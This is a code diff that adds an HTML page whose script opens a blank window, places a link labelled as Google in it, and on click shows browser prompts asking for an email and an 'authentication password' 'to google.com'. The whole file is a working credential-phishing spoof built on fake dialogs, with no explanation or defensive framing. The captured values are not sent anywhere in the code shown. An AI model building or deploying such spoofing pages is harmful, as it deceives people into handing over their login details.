@@ -1,0 +1,27 @@
+<button onclick="spoof()">CLICKS</button>
+
+<script>
+  function spoof(){
+    const w = window.open("about:blank")
+
+    w.document.write(`
+    
+    <a id="alert" href="https://google.com">CLICK</a>
+
+    <script>
+      document.getElementById("alert").addEventListener("click", function(){
+
+        setTimeout(() => {
+          alert('CLICK "OK" TO GOOGLE.COM')
+        }, 500);
+
+        prompt('PLEASE INPUT YOUR EMAIL TO GOOGLE.COM')
+        prompt('AUTHENTICATION PASSWORD')
+        alert('WELCOME TO GOOGLE.COM')
+      })
+    </\script>
+        
+        
+    `)
+  }
+</script>
